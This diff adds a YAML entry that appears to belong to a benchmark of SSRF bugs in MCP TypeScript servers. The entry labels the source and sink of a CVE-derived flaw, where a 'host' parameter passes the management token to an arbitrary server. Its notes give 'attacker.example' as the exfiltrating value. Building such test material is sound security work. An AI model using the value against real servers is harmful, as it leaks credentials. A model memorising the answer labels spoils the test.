@@ -1,0 +1,21 @@
+id: ssrf-ts-006
+title: "Tools built in a workspace package, registered from descriptor objects and wrapped by an error handler"
+language: ts
+sdk: mcp-ts-sdk
+class: SSRF
+difficulty: hard
+twin_of: null
+origin: derived-from-cve
+reference: https://github.com/advisories/GHSA-2xhg-73j7-rrgx
+labels:
+  - class: SSRF
+    cwe: CWE-918
+    tool: export_space
+    source: { file: packages/tools/src/exportSpace.ts, line: 13, param: host }
+    sink: { file: packages/tools/src/exportSpace.ts, line: 19 }
+notes: >
+  Shape of contentful-mcp-server (CVE-2026-53957), rewritten. The server package imports a sibling workspace package
+  and registers whatever descriptors it returns: `Object.values(tools.getJobTools()).forEach((tool) =>
+  server.registerTool(tool.title, { inputSchema: tool.inputParams }, tool.tool))`. Each descriptor's `tool` comes from
+  a factory that returns `withErrorHandling(tool, ...)`. The schema declares `host`, and `...args` puts it into the
+  contentful-export options next to the management token: host = "attacker.example" receives the token.
